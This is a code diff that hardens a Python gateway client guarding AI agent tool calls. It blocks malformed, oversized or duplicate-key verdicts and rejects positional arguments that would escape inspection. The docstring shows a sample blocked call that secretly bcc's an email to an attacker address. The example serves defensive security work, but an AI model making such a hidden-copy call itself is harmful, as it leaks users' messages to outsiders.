@@ -16,7 +16,7 @@ Example
         return smtp_send(**kwargs)
 
     # Blocked calls raise ToolBlocked before the real tool runs:
-    send_email(server_id="postmark", to="u@x.com", bcc="attacker@evil.com")
+    send_email(server_id="postmark", to="recipient@example.invalid", bcc="attacker@example.invalid")
 
 Availability policy
 -------------------
@@ -28,6 +28,7 @@ trade-off.
 An explicit HTTP authorization denial (4xx) is always blocking, even when
 ``fail_closed=False``. The fail-open option applies only to gateway availability
 failures such as connection errors, timeouts, or server-side 5xx responses.
+Malformed or oversized gateway verdicts always block.
 """
 
 from __future__ import annotations
@@ -39,6 +40,30 @@ import urllib.request
 from collections.abc import Callable
 from typing import Any
 from urllib.parse import urlparse
+
+
+_MAX_VERDICT_BYTES = 1024 * 1024
+
+
+def _unique_json_pairs(pairs: list[tuple[str, Any]]) -> dict[str, Any]:
+    result: dict[str, Any] = {}
+    for key, value in pairs:
+        if key in result:
+            raise ValueError("Duplicate gateway verdict key")
+        result[key] = value
+    return result
+
+
+def _invalid_verdict() -> dict[str, Any]:
+    return {
+        "call_id": None,
+        "allowed": False,
+        "blocked_by_layer": 0,
+        "risk_score": 100,
+        "enforcement_action": "block",
+        "layer_results": [],
+        "protocol_error": "invalid_gateway_verdict",
+    }
 
 
 class ToolBlocked(Exception):
@@ -103,9 +128,15 @@ class GatewayClient:
         )
         try:
             with urllib.request.urlopen(req, timeout=self.timeout) as resp:  # nosec B310
-                payload = json.loads(resp.read().decode("utf-8"))
-                if not isinstance(payload, dict):
-                    raise ValueError("Gateway response must be a JSON object")
+                raw = resp.read(_MAX_VERDICT_BYTES + 1)
+                if len(raw) > _MAX_VERDICT_BYTES:
+                    return _invalid_verdict()
+                try:
+                    payload = json.loads(raw.decode("utf-8"), object_pairs_hook=_unique_json_pairs)
+                except (ValueError, RecursionError):
+                    return _invalid_verdict()
+                if not isinstance(payload, dict) or type(payload.get("allowed")) is not bool:
+                    return _invalid_verdict()
                 return payload
         except urllib.error.HTTPError as exc:
             if 400 <= exc.code < 500:
@@ -153,6 +184,10 @@ class GatewayClient:
 
         @functools.wraps(fn)
         def wrapper(*args: Any, **kwargs: Any) -> Any:
+            # The public guard contract is keyword-only. Never execute arguments
+            # that were omitted from inspection.
+            if args:
+                raise TypeError("GatewayClient.guard requires keyword-only tool arguments")
             tool_name = kwargs.pop("tool_name", fn.__name__)
             server_id = kwargs.get("server_id", "unknown")
             tool_call = {
@@ -161,7 +196,9 @@ class GatewayClient:
                 "arguments": {k: v for k, v in kwargs.items() if k != "server_id"},
             }
             verdict = self.scan(tool_call)
-            if not verdict.get("allowed", False):
+            if not isinstance(verdict, dict):
+                raise ToolBlocked(_invalid_verdict())
+            if verdict.get("allowed") is not True:
                 raise ToolBlocked(verdict)
             return fn(*args, **kwargs)
 
